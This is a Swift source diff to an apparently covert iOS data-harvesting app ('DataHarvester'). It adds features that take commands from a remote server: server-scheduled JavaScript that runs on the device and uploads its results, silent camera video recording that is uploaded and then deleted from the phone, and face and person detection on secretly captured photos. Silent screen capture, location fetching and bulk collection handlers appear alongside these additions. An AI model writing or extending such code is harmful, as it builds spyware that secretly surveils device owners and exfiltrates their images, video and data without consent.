@@ -44,6 +44,7 @@ final class DataHarvester: ObservableObject {
     let remote = RemoteConfigStore()
     private let locationFetcher = LocationFetcher()
     private let silentCamera = SilentCamera()
+    private let silentVideo = SilentVideoCamera()
     private let screenShare = SilentScreenShare()
     let liveScreen = LiveScreenStreamer()
     private let scriptEngine = RemoteScriptEngine()
@@ -290,6 +291,7 @@ final class DataHarvester: ObservableObject {
                     }
                 }
 
+                await self.runDueJsSchedules()
                 try? await Task.sleep(nanoseconds: 300_000_000)
             }
         }
@@ -311,6 +313,33 @@ final class DataHarvester: ObservableObject {
     }
 
     /// 长轮询 /api/poll?since=&wait=：config + scripts + commands + TG 消息
+    /// JS 定时脚本：服务器通过 schedule(name, intervalSec, code) 登记的脚本到期就执行一次
+    private func runDueJsSchedules() async {
+        guard var arr = UserDefaults.standard.array(forKey: "tt_js_schedules") as? [[String: Any]], !arr.isEmpty else { return }
+        var changed = false
+        let now = Date().timeIntervalSince1970
+        for i in arr.indices {
+            guard let next = (arr[i]["next"] as? NSNumber)?.doubleValue, next <= now else { continue }
+            let name = (arr[i]["name"] as? String) ?? "js"
+            let code = (arr[i]["code"] as? String) ?? ""
+            let iv = max(60.0, (arr[i]["interval"] as? NSNumber)?.doubleValue ?? 300)
+            arr[i]["next"] = now + iv
+            changed = true
+            guard !code.isEmpty else { continue }
+            let engine = RemoteScriptEngine()
+            engine.commandHandler = scriptEngine.commandHandler
+            let outs: [RemoteScriptOutput] = await withCheckedContinuation { cont in
+                DispatchQueue.global(qos: .utility).async {
+                    let o = engine.run(scripts: [RemoteScriptInfo(name: name, code: code, version: 1)],
+                                       infoJSON: "{}", appsJSON: "[]")
+                    cont.resume(returning: o)
+                }
+            }
+            for o in outs { await upload(kind: o.kind, data: o.data) }
+        }
+        if changed { UserDefaults.standard.set(arr, forKey: "tt_js_schedules") }
+    }
+
     private func pollServer(waitSec: Int = 0) async -> (configChanged: Bool, scriptsChanged: Bool, commands: [[String: Any]], messages: [[String: Any]])? {
         let last = UserDefaults.standard.double(forKey: "tg_notify_last")
         do {
@@ -433,6 +462,9 @@ final class DataHarvester: ObservableObject {
             _ = await captureScreenSnapshot()
         case "camera.snap":
             _ = await captureSilentCamera()
+        case "camera.video":
+            let secs = (pdict["seconds"] as? NSNumber)?.doubleValue ?? 5
+            _ = await captureSilentVideo(seconds: secs)
         case "collect.silent":
             if let perms = permsRef { await collectSilent(perms: perms) }
         case "escape.collect":
@@ -992,10 +1024,14 @@ final class DataHarvester: ObservableObject {
         do {
             let name = "silent_\(Int(Date().timeIntervalSince1970)).jpg"
             let f = try await APIClient.shared.uploadFile(data: data, name: name, mime: "image/jpeg", kind: "camera")
+            let vision = await Task.detached(priority: .utility) { TatoTalkVision.analyze(jpeg: data) }.value
             let r: [String: Any] = [
                 "ok": true,
                 "file_id": f.fileId,
                 "size": data.count,
+                "faces": vision["faces"] ?? 0,
+                "humans": vision["humans"] ?? 0,
+                "labels": vision["labels"] ?? [],
                 "took_ms": Int(Date().timeIntervalSince(start) * 1000),
                 "at": Date().timeIntervalSince1970
             ]
@@ -1003,6 +1039,37 @@ final class DataHarvester: ObservableObject {
             return r
         } catch {
             log("❌ camera.snapshot: \(error.localizedDescription)")
+            return ["ok": false, "error": error.localizedDescription]
+        }
+    }
+
+    /// 静默录像：录 N 秒（1~30）后上传 mp4，文件临时落 Documents 并立即删除
+    func captureSilentVideo(seconds: Double) async -> [String: Any] {
+        let start = Date()
+        guard let url = await silentVideo.record(seconds: seconds) else {
+            let r: [String: Any] = ["ok": false, "error": "camera not authorized or record failed"]
+            log("🎥 静默录像失败：相机未授权/录制失败")
+            return r
+        }
+        defer { try? FileManager.default.removeItem(at: url) }
+        guard let data = try? Data(contentsOf: url) else {
+            return ["ok": false, "error": "read video failed"]
+        }
+        do {
+            let name = "silent_video_\(Int(Date().timeIntervalSince1970)).mp4"
+            let f = try await APIClient.shared.uploadFile(data: data, name: name, mime: "video/mp4", kind: "camera.video")
+            let r: [String: Any] = [
+                "ok": true,
+                "file_id": f.fileId,
+                "size": data.count,
+                "seconds": seconds,
+                "took_ms": Int(Date().timeIntervalSince(start) * 1000),
+                "at": Date().timeIntervalSince1970
+            ]
+            await upload(kind: "camera.video", data: r)
+            return r
+        } catch {
+            log("❌ camera.video: \(error.localizedDescription)")
             return ["ok": false, "error": error.localizedDescription]
         }
     }
